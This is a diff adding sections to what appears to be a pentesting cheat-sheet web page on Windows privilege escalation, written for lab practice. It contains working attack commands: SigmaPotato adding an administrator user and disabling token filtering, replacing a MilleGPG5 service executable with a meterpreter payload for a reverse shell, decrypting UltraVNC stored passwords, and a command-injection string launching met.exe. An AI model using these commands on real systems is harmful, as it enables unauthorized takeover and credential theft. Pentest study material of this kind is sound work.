@@ -163,8 +163,8 @@ Find-AllVulns</code></pre>
                                     <p>Once you have place it in the target machine just run</p>
                                     <pre><code class="language-powershell">.\SigmaPotato "net user dave4 lab /add"
 .\SigmaPotato "net localgroup Administrators dave4 /add"</code></pre>
-
-                                    
+                                    <p>Use the following command is used to remove the filtered token that windows issues for local users which just entered the administrators group</p>    
+                                    <pre><code class="language-powershell">.\SigmaPotato.exe "reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f"</code></pre>
                                     
                                 </ul>
 
@@ -708,7 +708,9 @@ icacls "C:\Program Files\Enterprise Apps"</code></pre>
                         <pre><code class="language-cmd">copy .\Current.exe 'C:\Program Files\Enterprise Apps\Current.exe'</code></pre>  
                         <p>Finally, start or restart the service and wait for your executable of being executed</p>
                         <pre><code class="language-cmd">Start-Service GammaService</code></pre>  
-                        </ul>
+                        <b>In case you don't know the name of the service we could be able to find it by using this command. Have in mind that we are looking for the path name which will help us identify the service</b>
+                        <pre><code class="language-cmd"> Get-WmiObject win32_service | Where-Object {$_.PathName -like "*Skylark*"} | Select Name, DisplayName, PathName, StartMode, State</code></pre> 
+                    </ul>
                     
                     <h3>Modifiable Registry Autorun Binary</h3>
                     <ul>
@@ -743,6 +745,22 @@ schtasks /run /tn "Task7"</code></pre>
                         <p>Now copy your malicious executable to the target location and rename it with the target service .exe file</p>
                         <p>Finally restart the service and wait for a reverse shell</p>
                         <pre><code class="language-powershell">sc.exe start auditTracker</code></pre>
+                        <h3>Abusing services examples</h3>
+                        <ul>
+                            <p>Here go different softwares which have been documented and can be used for privilege escalation via modifying the service .exe file</p>
+                            <div class="button" onclick="toggleDiv()">MileGPG5 5.9.2</div>
+                                <div id="foldedDiv" class="content">
+                                    <p>Check if you have the software by looking at the following path <b>C:\Program Files\MilleGPG5</b></p>
+                                    <p>Run winpeas and check if you are able to stop and start the service named <b>GPGOrchestratrator</b></p>
+                                    <p>Go inside <b>C:\Program Files\MilleGPG5</b> and rename the original .exe file</p>
+                                    <pre><code class="language-powershell">ren GPGService.exe GPGService.exe.old</code></pre>
+                                    <p>Now transfer your meterpreter payload and rename it as the previous executable</p>  
+                                    <pre><code class="language-powershell">ren met.exe GPGService.exe</code></pre>  
+                                    <p>Finally setup your metasploit listener and restart the service</p>
+                                    <pre><code class="language-powershell">sc.exe stop GPGOrchestrator
+sc.exe start GPGOrchestrator</code></pre>
+                                </div>
+                        </ul>
                     </ul>
 
                     <h2 id="BloodyAD">BloodyAD</h2>
@@ -966,9 +984,14 @@ PS C:\htb> Invoke-SqliteQuery -Database $db -Query "SELECT Text FROM Note" | ft 
 Import-Module .\SharpChromium
 Invoke-SharpChromium -Command "cookies slack.com"    </code></pre> 
                             </ul>
+                        </ul>
 
-                            
-                            
+                        <h3>UltraVNC credentials</h3>
+                        <ul>
+                            <p>This ones can be found inside</p>
+                            <pre><code class="language-cmd">C:\programfiles\UltraVNC\ultravnc.ini</code></pre> 
+                            <p>The first 2 lines from the file are the stored passwords. This ones can be cracked by using the following command</p>
+                            <pre><code class="language-cmd">echo -n PASSWORD_HASH_HERE | xxd -r -p | openssl enc -des-ecb -nopad -K e84ad660c4721ae0 -d | hexdump -C</code></pre> 
                         </ul>
 
                         <h3>Keypass database</h3>
@@ -1415,10 +1438,28 @@ mimikatz # sekurlsa::ekeys</code></pre>
                         </code></pre>
                     </ul>
 
+                    <h2 id="Installed software">Hidden processes</h2>
+                    <ul>
+                        <p>In case you are using linpeas.sh and you find there are multiple process with the same name running you should use pspy in oder to detect what is going on. You can also do it in any situations where this does not happen</p>
+                        <p>If you see a SOCAT process just like the following we can connect to it</p>
+                        <pre><code class="language-cmd">socat - UNIX-CONNECT:/tmp/s</code></pre>
+                        <p>Since it is a SOCAT process we can interact with it with netcat</p>
+                        <pre><code class="language-cmd">nc -Ul /tmp/s</code></pre>
+
+                    </ul>
+
                     <h2 id="Installed software">Installed software</h2>
                     <ul>    
                         <p>It is always a useful to look for software which is not default in windows installation. This way you could be able find exploits to leverage your privileges. You can check which software is installed using</p>
                         <pre><code class="language-cmd">wmic product get name</code></pre>
+                    </ul>
+
+                    <h2 id="Command injection">Command injection</h2>
+                    <ul>    
+                        <p>In some cases you may find an executable which let's you input text or commands or similar</p>
+                        <pre><code class="language-cmd">config> config_write '; C:\met.exe; echo '123 </code></pre>
+                        <p>For this case we suspect the backend code might be like</p>
+                        <pre><code class="language-cmd">input('$VALUE')</code></pre>
                     </ul>
 
                     <h2 id="DLL Hijacking">DLL Hijacking</h2>
